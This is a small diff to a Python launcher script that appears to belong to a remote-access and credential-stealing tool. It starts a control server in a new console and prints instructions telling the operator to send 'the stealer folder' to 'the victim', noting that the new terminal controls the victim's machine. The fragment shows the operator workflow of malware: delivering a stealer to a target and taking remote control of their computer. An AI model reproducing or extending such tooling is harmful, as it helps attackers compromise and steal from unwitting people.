@@ -71,7 +71,7 @@ def main() -> None:
         [sys.executable, str(server_script)],
         creationflags=subprocess.CREATE_NEW_CONSOLE if sys.platform == "win32" else 0,
     )
-    print("\nEverything looks to be working correctly. Send malware.py to the victim.")
+    print("\nEverything looks to be working correctly. Send the stealer folder to the victim.")
     print("\nThe terminal that has just been opened is for controlling the victim's machine.")
 
 
